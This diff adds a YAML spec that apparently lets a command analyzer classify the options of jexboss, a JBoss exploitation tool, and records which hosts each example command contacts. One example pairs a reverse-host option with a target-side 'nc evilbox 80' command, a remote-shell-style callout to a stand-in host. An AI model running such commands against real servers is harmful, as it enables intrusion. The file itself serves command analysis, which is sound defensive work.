@@ -1,0 +1,40 @@
+names: [jexboss, jexboss.py]
+# `-host` one server, `-file` a list of them, `-network` a range; `--cmd` is run on the target
+syntax: words
+options:
+  "-host": {kind: host}
+  "-u": {kind: host}
+  "-file": {kind: file, role: list}
+  "-network": {kind: host, forms: [bare]}
+  "--proxy": {kind: host}
+  "-P": {kind: host}
+  "--reverse-host": {kind: host, forms: [bare]}
+  "-r": {kind: host, forms: [bare]}
+  "--cmd": {kind: line, where: target, shell: sh}
+  "-x": {kind: line, where: target, shell: sh}
+  "--proxy-cred": {kind: credential}
+  "-L": {kind: credential}
+  "--jboss-login": {kind: credential}
+  "-J": {kind: credential}
+  "-out": {kind: file, role: written}
+  "-results": {kind: file, role: written}
+  "-mode": {kind: setting}
+  "-ports": {kind: setting}
+  "--gadget": {kind: setting}
+  "--timeout": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "jexboss -host http://192.0.2.10:8080 -L evil.io --proxy-cred evil.io --jboss-login evil.io -J evil.io -out evil.io -results evil.io"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io]
+  - line: "jexboss -mode file-scan -file hosts.txt"
+    contacts: []
+    files: {all: [hosts.txt]}
+    runs: [jexboss]
+  - line: "jexboss -host app01:8080 -P proxybox:3128"
+    contacts: [app01, proxybox]
+  - line: "jexboss -u http://app01:8080 -r 192.0.2.9:4444 -x 'nc evilbox 80'"
+    contacts: [app01, "192.0.2.9", evilbox]
+  - line: "jexboss 5.1.0 is installed"
+    contacts: []
